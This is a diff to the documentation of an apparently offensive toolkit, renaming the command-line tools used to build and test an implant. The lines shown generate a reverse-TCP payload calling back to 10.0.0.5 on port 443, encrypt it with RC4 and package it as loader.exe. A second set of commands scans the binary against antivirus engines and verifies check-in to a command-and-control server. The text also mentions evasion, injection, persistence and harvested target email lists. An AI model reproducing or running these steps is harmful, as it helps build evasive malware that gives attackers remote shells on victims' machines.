@@ -58,9 +58,9 @@ Output feeds into Kasturi (target email lists) and Jebat (infrastructure map).
 ## 2. Build the Implant (Badang — attacker side)
 
 ```bash
-badang generate --payload reverse-tcp --host 10.0.0.5 --port 443
-badang encrypt --method rc4 --key <hex>
-badang package --format exe --output loader.exe
+badang-pahlawan generate --payload reverse-tcp --host 10.0.0.5 --port 443
+badang-pahlawan encrypt --method rc4 --key <hex>
+badang-pahlawan package --format exe --output loader.exe
 ```
 
 | Step | What happens |
@@ -87,9 +87,9 @@ The binary contains everything: loader checks, evasion patches, injection, persi
 Before anything leaves your machine, Tuah runs it through a Docker sandbox with three AV engines.
 
 ```bash
-tuah scan ./loader.exe            # single binary scan
-tuah inspect ./output/            # classify + scan entire directory
-tuah test ./loader.exe            # full chain: scan + execute + verify Jebat checkin
+tuah-bendahara scan ./loader.exe            # single binary scan
+tuah-bendahara inspect ./output/            # classify + scan entire directory
+tuah-bendahara test ./loader.exe            # full chain: scan + execute + verify Jebat checkin
 ```
 
 ### Single binary scan
